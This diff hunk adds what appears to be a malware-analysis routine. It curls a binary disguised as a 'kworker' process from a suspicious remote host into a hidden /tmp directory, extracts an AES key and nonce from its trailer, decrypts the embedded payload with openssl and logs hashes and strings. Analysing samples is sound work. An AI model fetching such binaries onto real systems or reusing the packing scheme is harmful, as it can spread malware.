@@ -1,0 +1,21 @@
+try:
+ D='/tmp/.w102v-1110382'
+ sh('mkdir -p '+D)
+ F=D+'/kworker-u8-ac0e';E=D+'/e'
+ U='https://ddoo.tmptmptmpdd222.com:2083/co51euifnhqq0fg479tukc3hqe/kworker-u8-ac0e'
+ if not os.path.exists(F):sh('curl -sS -m 600 -o '+F+' '+U)
+ vb=open(F,'rb').read()
+ L('V','SZ',len(vb),hashlib.sha256(vb).hexdigest())
+ ho=u32(vb,len(vb)-8);h=vb[ho:ho+0x5c]
+ L('V','HDR',hx(h))
+ L('V','TRL','%08x'%ho,'%08x'%u32(vb,len(vb)-4))
+ fc=u32(h,12);f4c=u32(h,0x4c);nonce=h[0x10:0x1c];k0=vb[0x5160:0x5180]
+ L('V','HF',ord(h[4]),ord(h[5]),u32(h,8),fc,f4c,hx(nonce),hx(h[0x1c:0x2c]),hx(k0))
+ off=ho-fc-f4c
+ L('V','OFF',off,hex(off))
+ if not os.path.exists(E):
+  sh('tail -c +'+str(off+1)+' '+F+' | head -c '+str(fc)+' > '+D+'/c')
+  sh('openssl enc -d -aes-256-ctr -K '+binascii.hexlify(k0)+' -iv '+binascii.hexlify(nonce+chr(0)*3+chr(2))+' -in '+D+'/c -out '+E+' 2>&1')
+ pt=open(E,'rb').read()
+ L('V','PT',len(pt),hx(pt[:8]),hashlib.sha256(pt).hexdigest())
+ L('V','STUB',sh('head -c 26384 '+F+' | strings -n 5 | head -50'))
